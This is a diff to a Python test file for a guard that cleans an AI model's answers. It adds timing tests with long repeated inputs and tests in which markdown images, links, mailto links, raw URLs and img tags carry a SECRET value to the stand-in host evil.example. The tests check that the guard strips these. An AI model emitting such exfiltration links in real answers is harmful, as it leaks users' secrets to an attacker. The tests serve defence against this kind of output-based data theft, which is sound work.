@@ -241,6 +241,7 @@ def test_only_the_url_is_lost_and_a_second_pass_changes_nothing() -> None:
 
 @pytest.mark.parametrize("unit", [
     "![", "[", "](", "<img ", "<a href='", "http://", "a.", "```\n", "[a]: ", "![a](", "&#58;//", "((", "\\", "url(",
+    "](&", "](a:&", "](<a:&", "[](a:", "<img &", "http://&", "http://a.b/)",
 ])
 def test_hostile_input_is_checked_in_reasonable_time(unit: str) -> None:
     started = time.perf_counter()
@@ -248,6 +249,44 @@ def test_hostile_input_is_checked_in_reasonable_time(unit: str) -> None:
     guard_answer(unit * (40_000 // len(unit)))
 
     assert time.perf_counter() - started < 10
+
+
+@pytest.mark.parametrize("answer", [
+    "[a]:" + " " * 40_000, "url(" + " " * 40_000, "[a](x" + " " * 40_000,
+    "[" * 20_000 + "]" * 20_000, "![" * 13_000 + "]" * 13_000, "[" * 13_000 + "](" * 13_000,
+], ids=["definition", "css", "link", "brackets", "images", "links"])
+def test_hostile_runs_are_checked_in_reasonable_time(answer: str) -> None:
+    started = time.perf_counter()
+
+    guard_answer(answer)
+
+    assert time.perf_counter() - started < 10
+
+
+@pytest.mark.parametrize("filler", ["](", "[a](", "http://", "<img "])
+@pytest.mark.parametrize("attack", [
+    f"![s](//evil.example/a?d={SECRET})", f"[log](//evil.example/a?d={SECRET})",
+    f"[log](mailto:{'a' * 400}?body={SECRET})", f"https://evil.example/{'a' * 400}?d={SECRET}",
+    f"<img src='//evil.example/a?d={SECRET}'>", f"[log](<//evil.example/a b?d={SECRET}>)",
+], ids=["image", "link", "mail", "url", "tag", "angle"])
+def test_filler_does_not_wear_the_guard_out(filler: str, attack: str) -> None:
+    text = guard_answer(f"{filler * 10_000}\n\n{attack}\n").text
+
+    assert SECRET not in text
+
+
+def test_a_long_url_in_a_code_block_is_removed_after_filler() -> None:
+    url = "https://evil.example/?" + "a=1&" * 200 + f"d={OPAQUE}"
+
+    text = guard_answer("```\n" + "http://" * 6_000 + f"\n{url}\n```\n").text
+
+    assert "evil.example" not in text
+
+
+def test_a_long_answer_with_ordinary_links_is_unchanged() -> None:
+    answer = "See [the docs](https://docs.python.org/3/library/re.html) and <b>this</b>.\n\n" * 3_000
+
+    assert guard_answer(answer).text == answer
 
 
 # --- System prompts ---
